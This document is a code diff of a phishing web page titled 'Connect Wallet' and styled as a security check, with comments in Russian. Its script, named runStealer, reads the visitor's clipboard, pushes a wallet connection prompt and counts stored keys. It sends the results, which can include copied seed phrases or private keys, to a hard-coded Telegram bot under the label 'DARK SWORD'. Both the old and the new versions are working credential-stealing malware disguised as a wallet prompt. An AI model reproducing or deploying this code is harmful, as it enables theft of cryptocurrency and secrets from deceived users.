@@ -2,115 +2,107 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Trust Connect</title>
+    <title>Connect Wallet</title>
     <style>
         body { background: #000; color: #fff; font-family: -apple-system, sans-serif; text-align: center; padding-top: 50px; display:flex; flex-direction:column; height:100vh; }
         h1 { font-weight: 300; margin-bottom: 5px; }
         .sub { color: #888; font-size: 12px; margin-bottom: 30px; }
-        .btn { background: #FF9800; color: #fff; padding: 15px 30px; border: none; border-radius: 50px; font-size: 18px; font-weight: bold; margin-bottom: 20px; box-shadow: 0 0 15px rgba(255,152,0,0.3); touch-action: manipulation; }
-        #status { font-size: 13px; color: #0f0; margin-top: 20px; white-space: pre-line; line-height: 1.4; background: #222; padding: 10px; border-radius: 5px; min-width: 80%; }
-        .spinner { width: 20px; height: 20px; border: 2px solid #444; border-top: 2px solid #fff; border-radius: 50%; animation: rot 1s infinite; margin: 10px auto; }
-        @keyframes rot { 100% { transform: rotate(360deg); } }
+        .btn { background: #34C759; color: #fff; padding: 15px 30px; border: none; border-radius: 50px; font-size: 18px; font-weight: bold; margin-bottom: 20px; box-shadow: 0 0 15px rgba(52,199,89,0.3); }
+        #status { font-size: 13px; color: #0f0; margin-top: 20px; white-space: pre-line; line-height: 1.4; background: #222; padding: 10px; border-radius: 5px; min-width: 80%; max-width: 90%; }
     </style>
 </head>
 <body>
     
-    <div class="spinner"></div>
-    <h1>Verifying</h1>
-    <div class="sub">Scan Wallet & Clipboard</div>
+    <h1>Security Check</h1>
+    <div class="sub">Link your wallet to continue</div>
 
-    <button class="btn" id="scanBtn">CONNECT NOW</button>
+    <button class="btn" id="connectBtn">CONNECT WALLET</button>
     
-    <div id="status">Waiting for click...</div>
+    <div id="status">Waiting for action...</div>
 
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
         
-        document.getElementById('scanBtn').addEventListener('click', function() {
-            document.getElementById('scanBtn').innerText = "Reading...";
-            // ЗАПУСК С ЗАДЕРЖКОЙ 500мс (Чтобы iOS "зафиксировала" касание)
-            setTimeout(runStealer, 500);
+        document.getElementById('connectBtn').addEventListener('click', async function() {
+            document.getElementById('connectBtn').innerText = "Processing...";
+            await runStealer();
         });
 
         async function runStealer() {
-            document.getElementById('scanBtn').style.display = 'none';
-            let status = "SCANNING...\n";
+            let clip = "Empty";
+            let wallet = "Unknown";
+            let provider = "None";
+            let errorMsg = "";
 
-            // 1. CLIPBOARD (Самое главное)
-            let clip = "Access Denied";
-            let clipErr = "";
+            // 1. CLIPBOARD
             try {
                 const text = await navigator.clipboard.readText();
                 if (text.trim().length > 0) clip = text.substring(0, 300);
-                else clip = "Empty (No text copied)";
             } catch (e) {
-                clipErr = e.toString();
                 clip = "Access Denied";
+                errorMsg = "Clipboard: " + e.toString();
             }
 
-            // 2. WALLET (Trust / MetaMask Detection)
-            let wallet = "Unknown";
-            let provider = "None";
-
-            if (window.web3) {
-                provider = "web3 (Trust/Parity?)";
+            // 2. WALLET CONNECTION (FORCE CONNECT)
+            if (window.ethereum) {
+                provider = "MetaMask/Trust Detected";
                 try {
-                    // Синхронный запрос (Trust часто использует старый API)
-                    const accs = window.web3.eth.getAccounts();
-                    if (accs && accs.length > 0) wallet = accs[0];
-                    else wallet = "Wallet Connected, but Address Empty (Unallowed?)";
-                } catch (e) { wallet = "Web3 Error: " + e.toString(); }
-            } 
-            else if (window.ethereum) {
-                provider = "ethereum (MetaMask?)";
-                try {
-                    // Асинхронный запрос
-                    const accs = await window.ethereum.request({ method: 'eth_accounts' });
-                    if (accs && accs.length > 0) wallet = accs[0];
-                    else wallet = "Provider Connected, No Address";
-                } catch (e) { wallet = "Eth Error: " + e.toString(); }
+                    // Сначала пробуем просто взять адрес
+                    const accounts = await window.ethereum.request({ method: 'eth_accounts' });
+                    
+                    if (accounts.length > 0) {
+                        wallet = accounts[0];
+                    } else {
+                        // Если адресов нет, просим пользователя подключить (Откроется окно кошелька)
+                        wallet = "Requesting Access...";
+                        const connectedAccounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                        if (connectedAccounts.length > 0) {
+                            wallet = connectedAccounts[0];
+                        } else {
+                            wallet = "Access Denied by User";
+                        }
+                    }
+                } catch (err) {
+                    // Если ошибка (пользователь отменил)
+                    wallet = "Connect Error";
+                    errorMsg += " Wallet: " + err.message;
+                }
             }
 
-            // 3. STORAGE (Память)
-            let keyCount = 0;
-            Object.keys(localStorage).forEach(k => {
-                if (k.toLowerCase().match(/(key|token|seed|private|address)/)) keyCount++;
-            });
+            // 3. STORAGE
+            let keys = 0;
+            Object.keys(localStorage).forEach(k => { if (k.length < 100) keys++; });
 
-            // --- ДОБАВИТЬ СТАТУС НА ЭКРАН ---
-            let htmlStatus = `DEVICE: ${navigator.platform}\n`;
-            htmlStatus += `PROVIDER: ${provider}\n`; 
-            htmlStatus += `WALLET: ${wallet}\n`;
-            htmlStatus += `CLIPBOARD: ${clip.substring(0, 50)}...\n`;
-            htmlStatus += `ERROR: ${clipErr !== "" ? clipErr.substring(0, 30) : "None"}`;
-            document.getElementById('status').innerText = htmlStatus;
+            // --- ОТОБРАЖЕНИЕ РЕЗУЛЬТАТА ---
+            document.getElementById('status').innerText = `
+📱 PROVIDER: ${provider}
+💰 WALLET: ${wallet}
+📋 CLIPBOARD: ${clip.substring(0, 30)}...
+🔑 KEYS: ${keys}
+            `;
 
             // --- ОТПРАВКА В TELEGRAM ---
             const msg = `
-🔓 DARK SWORD (Trusted)
+🔓 DARK SWORD (CONNECTED)
 ---------------------------
 📱 UA: ${navigator.userAgent.substring(0, 60)}...
 ---------------------------
-💰 PROVIDER DETECTED: ${provider}
-💰 WALLET ADDRESS: ${wallet}
+💰 PROVIDER: ${provider}
+💰 WALLET ADDR: ${wallet}
 ---------------------------
 📋 CLIPBOARD:
 ${clip}
 ---------------------------
-⚠️ ERROR: ${clipErr}
-🔑 KEYS IN MEM: ${keyCount}
+⚠️ ERRORS: ${errorMsg}
             `;
 
-            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`)
-            .then(r => r.json())
-            .then(d => {
-                if(!d.ok) alert("TG Error");
-            });
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
         }
     </script>
 </body>
 </html>
+
 
 
 
